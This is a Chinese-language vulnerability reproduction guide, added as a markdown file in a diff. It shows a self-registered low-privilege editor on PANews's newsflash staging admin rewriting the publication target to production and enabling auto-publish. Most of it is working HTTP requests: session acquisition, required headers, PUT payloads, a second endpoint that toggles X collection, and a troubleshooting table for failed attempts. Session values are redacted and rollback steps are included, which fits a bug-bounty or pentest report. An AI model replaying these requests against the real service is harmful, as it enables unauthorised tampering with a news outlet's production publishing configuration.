@@ -1,0 +1,169 @@
+# PANews newsflash staging admin：低权 editor 越界把发布目标持久化改为生产环境
+
+> 会话值全部脱敏为 <REDACTED>。复现时换成自己换签得到的低权 editor 会话。
+
+## 0) 前置
+
+| 项 | 要求 |
+|---|---|
+| 会话 | `Cookie: __Host-nf_user_session=<REDACTED>`，role=editor |
+| 会话来源 | 任意邮箱在 universal-api OTP 自助注册 → `PA-User-Session` → `GET /ssologin?token=<PA-User-Session>` 换签（主站 `administrator=null` 亦可） |
+| 必需请求头 | `Origin: https://panews-newsflash-staging-admin.panews.workers.dev`、`X-NF-CSRF: 1` |
+| 网络 | `curl --noproxy '*'` 直连，勿过系统代理 |
+
+## 1) 基线读取
+
+```http
+GET /api/v1/editorial/publication-settings HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+```
+
+```http
+HTTP/2 200
+{
+  "config": {"version": 2, "enabled": true, "environment": "dev",
+             "columnIds": {"dev": "166", "prod": "166"}},
+  "capabilities": {"mode": "live", "dev": true, "prod": true}
+}
+```
+
+要点：`capabilities.prod=true` 说明生产发布凭据已配置；`columnIds.prod` 已指向某个栏目 id。
+
+## 2) 越界写入：environment → prod（关闭自动发布）
+
+```http
+PUT /api/v1/editorial/publication-settings HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+X-NF-CSRF: 1
+Origin: https://panews-newsflash-staging-admin.panews.workers.dev
+Content-Type: application/json
+
+{"enabled":false,"environment":"prod","columnIds":{"dev":"166","prod":"166"},
+ "expectedVersion":3,"commandId":"<uuid>"}
+```
+
+```http
+HTTP/2 200
+{"config":{"id":"<REDACTED>","version":4,"enabled":false,"environment":"prod",
+           "columnIds":{"dev":"166","prod":"166"}}}
+```
+
+服务端接受了「从 dev 切到 prod」这个跨环境动作 → 无环境限制。
+
+## 3) 越界写入：同时打开自动发布并指向 prod
+
+```http
+PUT /api/v1/editorial/publication-settings HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+X-NF-CSRF: 1
+Origin: https://panews-newsflash-staging-admin.panews.workers.dev
+Content-Type: application/json
+
+{"enabled":true,"environment":"prod","columnIds":{"dev":"166","prod":"166"},
+ "expectedVersion":4,"commandId":"<uuid>"}
+```
+
+```http
+HTTP/2 200
+{"config":{"version":5,"enabled":true,"environment":"prod","autoFrom":1795073033628}}
+```
+
+`autoFrom` 被重置为当前时间——自动发布仅对之后新建的草稿生效。
+
+## 4) 对照组：只缺 Origin 就被挡
+
+同一 PUT，去掉 `Origin` 头：
+
+```http
+HTTP/2 403
+{"error":{"code":"ADMIN_ORIGIN_DENIED"}}
+```
+
+结论：防护只有 CSRF Origin 闸门，**没有**「只有 admin 可改 environment」的角色判据，也**没有**「staging 不得指向 prod」的限制。
+
+## 5) 目标核对：prod 列是真实生产栏目
+
+```http
+GET https://universal-api.panewslab.com/columns/166
+```
+
+```http
+HTTP/2 200
+{"id":"166","name":"PA一线","status":"APPROVED","ownerId":"166",
+ "lastPostAt":"2026-11-19T07:17:56Z"}
+```
+
+即 `columnIds.prod=166` 生产快讯栏目在生产 API 上真实存在、状态 APPROVED、仍在更新。
+
+## 6) 门控核对（决定严重度上限）
+
+```http
+GET /api/v1/system HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+```
+
+```http
+HTTP/2 200
+{"environment":"staging","mode":"review","realPublishEnabled":false}
+```
+
+`realPublishEnabled=false` + `mode=review` 在整轮操作中未变 → 实际生产发送仍被服务端拦。因此本条成立的是
+**「生产发布目标可被低权会话持久化改写」的配置层访问控制缺陷**，不是已完成的生产内容发布。
+它是「生产写入」链上的关键前置：一旦该开关被运维打开（或别的路径能把它打开），此前植入的 prod 指向会立即生效。
+
+## 7) 回滚（必做）
+
+```http
+PUT /api/v1/editorial/publication-settings HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+X-NF-CSRF: 1
+Origin: https://panews-newsflash-staging-admin.panews.workers.dev
+Content-Type: application/json
+
+{"enabled":true,"environment":"dev","columnIds":{"dev":"166","prod":"166"},
+ "expectedVersion":5,"commandId":"<uuid>"}
+```
+
+```http
+HTTP/2 200
+{"config":{"version":6,"enabled":true,"environment":"dev"}}
+```
+
+随后 GET 回读确认 `environment=dev`，并复核 `/api/v1/system` 仍为 `realPublishEnabled=false`。
+
+## 8) 附带的同类写面（同会话可及，需单独回滚）
+
+```http
+PUT /api/v1/system/settings HTTP/2
+Cookie: __Host-nf_user_session=<REDACTED>
+X-NF-CSRF: 1
+Origin: https://panews-newsflash-staging-admin.panews.workers.dev
+Content-Type: application/json
+
+{"xCollection":{"mode":"all_day"}}
+```
+
+回读 `xReception` 由 `enabled:false` / 停用态变为 `enabled:true, mode:"stream"` —— 这是真实业务动作（启停 X 采集），
+不是纯配置文本，测试后必须恢复。
+
+## 9) 失败原因排查
+
+| 现象 | 原因 |
+|---|---|
+| 403 `ADMIN_ORIGIN_DENIED` | 缺 `Origin: https://panews-newsflash-staging-admin.panews.workers.dev`（同源必须完全一致） |
+| 401 `ADMIN_SESSION_REQUIRED` | 未带 `__Host-nf_user_session` 或会话已过期，重新走 /ssologin 换签 |
+| 409 / 412 版本冲突 | `expectedVersion` 不是当前 version，先 GET 一次取最新值 |
+| 403 `ADMIN_CSRF_REQUIRED` 类 | 漏 `X-NF-CSRF: 1` |
+| 200 但回包 environment 未变 | 体字段名写错（是 `columnIds` 不是 `column_ids`），或 `expectedVersion` 已过期被静默忽略 |
+| 只有配置变化、无生产效果 | 看 `/api/v1/system`：`realPublishEnabled=false` 即门控在手，属于正常边界，不要写成"已发布" |
+| 拿到 CF 挑战页 / 假 200 | 走了系统代理/TUN，必须 `--noproxy '*'` |
+
+## 10) schema 来源
+
+`publication-settings` 的字段结构来自 staging 前端 `/_nuxt/CNiK6cA5.js` chunk 的静态还原，不靠猜字段。
+换实例时先下载该 chunk grep `publication-settings`、`expectedVersion`、`commandId` 确认契约。
